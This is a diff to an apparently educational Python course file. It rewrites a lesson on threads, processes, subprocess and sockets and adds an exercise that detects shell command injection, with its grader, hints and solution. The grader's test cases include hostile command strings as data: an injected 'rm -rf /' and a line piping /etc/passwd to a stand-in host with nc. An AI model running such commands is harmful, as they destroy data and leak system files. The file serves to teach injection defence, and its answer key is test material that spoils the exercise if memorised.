@@ -2972,30 +2972,29 @@ else:
   {
     id: "q9", world: "w22", title: "Real-OS: Threads, Processes & Sockets 🖥", xp: 150,
     story: `Some things a browser literally cannot do — spawn OS threads, fork processes, run a subprocess, or open a raw socket. That's exactly what the hands-on <b>Codespaces labs</b> are for. Here's the pattern for each so the lab isn't a cold start.`,
-    deepDive: `Pyodide (browser Python) has no OS process model, so these run in the labs, not here. The patterns you'll implement:
-<pre># 1) OS THREADS — overlap blocking I/O (network / disk)
+    deepDive: `Pyodide (browser Python) has <b>no OS process model</b> — it can't spawn threads, fork processes, run a subprocess, or open a raw socket. That's exactly what the <b>labs/</b> Codespaces labs cover. The four patterns you'll implement, and when to reach for each:
+<pre># 1) THREADS — overlap blocking I/O (network/disk); the GIL is released during I/O
 from concurrent.futures import ThreadPoolExecutor
-with ThreadPoolExecutor(max_workers=8) as pool:
-    results = list(pool.map(probe, hosts))   # N slow calls take ~1x, not Nx
+with ThreadPoolExecutor(max_workers=16) as pool:
+    results = list(pool.map(probe, hosts))   # 1000 slow calls ≈ one call's time
 
-# 2) PROCESSES — true CPU parallelism (bypass the GIL)
+# 2) PROCESSES — real CPU parallelism (each process has its OWN GIL + core)
 from multiprocessing import Pool
-with Pool(4) as pool:
-    hits = pool.map(crack_one, candidates)   # separate interpreters & cores
+with Pool() as pool:
+    hits = pool.map(crack_one, candidates)   # uses every core
 
-# 3) SUBPROCESS — run a real program SAFELY (no shell)
+# 3) SUBPROCESS — run a real program SAFELY
 import subprocess
-subprocess.run(["ping", "-c", "1", host])    # arg list => metacharacters inert
-# NEVER: subprocess.run(f"ping {host}", shell=True)   # injectable!
+subprocess.run(["ping", "-c", "1", host])        # list form => metacharacters inert
+# subprocess.run(f"ping {host}", shell=True)     # injectable command string!
 
-# 4) SOCKETS — a real TCP client
+# 4) SOCKETS — the raw network primitive behind every scanner/server
 import socket
 with socket.create_connection((host, 80), timeout=1) as s:
-    s.sendall(b"GET / HTTP/1.0\\r\\n\\r\\n"); data = s.recv(1024)</pre>
-<p><b>Threads vs processes:</b> threads win for I/O-bound work (waiting on the network/disk); processes win for CPU-bound work (the GIL serialises threads). Subprocess with an <b>argument list</b> is the safe way to shell out. Sockets are the primitive every scanner and server is built on.</p>
-<p><b>👉 Do it for real</b> in your Codespace (these can't run in the browser):</p>
-<pre>cd labs &amp;&amp; python check.py    # implement lab1_threads, lab2_multiprocessing,
-                               # lab3_subprocess, lab4_sockets  (then net-labs/)</pre>`,
+    s.sendall(b"GET / HTTP/1.0\\r\\n\\r\\n"); print(s.recv(1024))</pre>
+<p><b>Choosing the tool:</b> I/O-bound work (waiting on network/disk) → <b>threads</b> or asyncio; CPU-bound work (hashing, number-crunching) → <b>processes</b> (threads can't help — the GIL serialises them). <b>Pitfalls the lab makes you feel:</b> using threads for CPU work (zero speedup), forgetting to bound concurrency (socket/file-descriptor exhaustion), and building a shell string instead of an argument list (command injection).</p>
+<p><b>What you'll build (labs/):</b> lab1 a threaded host-prober, lab2 a multiprocessing hash-cracker, lab3 safe-vs-unsafe subprocess, lab4 a TCP echo client/server. <b>How to start:</b> header <b>🧪 Labs</b> button → one-click Codespace → <code>pip install -r requirements.txt</code> → <code>cd labs &amp;&amp; python check.py</code>, then fill each TODO until it reports ✅.</p>
+<p>You can't run threads/sockets in this browser tab — but you <b>can</b> nail the security rule from lab 3 right here 👇</p>`,
     why: `"Speed up 1,000 slow API calls?" → threads. "A CPU-bound hash crack?" → processes. "Shell out without command injection?" → an argument list with shell=False. These are classic interview splits, and the labs make you write each one.`,
     keyPoints: [
       "Threads = I/O-bound concurrency; multiprocessing = CPU-bound parallelism (GIL).",
@@ -3008,19 +3007,29 @@ with socket.create_connection((host, 80), timeout=1) as s:
       { title: "Python docs — logging HOWTO", url: "https://docs.python.org/3/howto/logging.html" },
       { title: "Python docs — asyncio", url: "https://docs.python.org/3/library/asyncio.html" },
     ],
-    concept: `Pick the right tool: threads for I/O, processes for CPU, arg-list subprocess for safety.`,
-    task: `Set <code>io_bound_tool</code> to <code>"threading"</code> or <code>"multiprocessing"</code> (which suits I/O-bound concurrency?), <code>cpu_bound_tool</code> to the one that gives true CPU parallelism, and <code>safe_subprocess</code> to True if passing a <b>list</b> (not a shell string) prevents injection.`,
-    starter: `# io_bound_tool = ?\n# cpu_bound_tool = ?\n# safe_subprocess = ?\n`,
+    concept: `A subprocess argument LIST is safe; a shell string with metacharacters is injectable — encode that rule.`,
+    task: `This is lab 3's security rule, and it runs right here. Implement <code>will_inject(cmd)</code>: return <b>False</b> when <code>cmd</code> is a <b>list</b> (the safe argument-vector form), and for a <b>string</b> return <b>True</b> only if it contains a shell metacharacter — any of <code>;</code> <code>|</code> <code>&amp;</code> <code>$(</code> <code>&gt;</code> <code>&lt;</code> — else False. (That's exactly why <code>subprocess.run([...])</code> is safe and <code>run(f"...", shell=True)</code> is not.)`,
+    starter: `def will_inject(cmd):\n    # list form (argument vector) is always safe -> False\n    # a shell string with a metacharacter (; | & $( > <) is injectable -> True\n    ...\n`,
     check: `
-if any(k not in globals() for k in ('io_bound_tool','cpu_bound_tool','safe_subprocess')):
-    _feedback = "Set io_bound_tool, cpu_bound_tool and safe_subprocess."
-elif str(io_bound_tool).lower() == "threading" and str(cpu_bound_tool).lower() == "multiprocessing" and safe_subprocess is True:
-    _passed = True; _feedback = "✅ Right tool for each job. Now run the real labs in a Codespace: cd labs && python check.py"
-else:
-    _feedback = f"Expected io_bound_tool 'threading', cpu_bound_tool 'multiprocessing', safe_subprocess True. Got {globals().get('io_bound_tool')!r}, {globals().get('cpu_bound_tool')!r}, {globals().get('safe_subprocess')!r}."
+try:
+    _cases = [
+        ("ping -c1 x; rm -rf /", True),
+        (["ping", "-c1", "x; rm -rf /"], False),
+        ("ping -c1 8.8.8.8", False),
+        ("cat /etc/passwd | nc evil 1234", True),
+        (["echo", "hello"], False),
+    ]
+    _ok = all(will_inject(c) is exp for c, exp in _cases)
+    if _ok:
+        _passed = True; _feedback = "✅ You encoded it: a list is always safe, a shell string with metacharacters is injectable. Now spawn real threads/processes/sockets in the Codespace — cd labs && python check.py"
+    else:
+        _bad = [(c, will_inject(c), exp) for c, exp in _cases if will_inject(c) is not exp]
+        _feedback = f"Not yet. A list must be False; a string with ; | & $( > < must be True; a clean string False. Failing: {_bad}"
+except NameError:
+    _feedback = "Define will_inject(cmd)."
 `,
-    hints: ["Threads overlap time spent WAITING (network/disk) — that's I/O-bound.", "multiprocessing runs separate interpreters on separate cores, bypassing the GIL — that's CPU-bound.", "A list arg like ['ping','-c','1',host] with shell=False makes ';' and '|' inert."],
-    solution: `io_bound_tool = "threading"\ncpu_bound_tool = "multiprocessing"\nsafe_subprocess = True\nprint(io_bound_tool, cpu_bound_tool, safe_subprocess)`,
+    hints: ["First: if isinstance(cmd, list): return False (the safe argument-vector form).", "Otherwise return any(ch in cmd for ch in [';','|','&','$(','>','<']).", "This is the exact difference between subprocess.run([...]) and run(f'...', shell=True)."],
+    solution: `def will_inject(cmd):\n    if isinstance(cmd, list):\n        return False\n    metachars = [";", "|", "&", "$(", ">", "<"]\n    return any(ch in cmd for ch in metachars)\n\nprint(will_inject("ping -c1 x; rm -rf /"), will_inject(["ping", "-c1", "x; rm -rf /"]))`,
   },
   {
     id: "q6", world: "w22", title: "Capstone: a CLI Audit Tool", xp: 200,
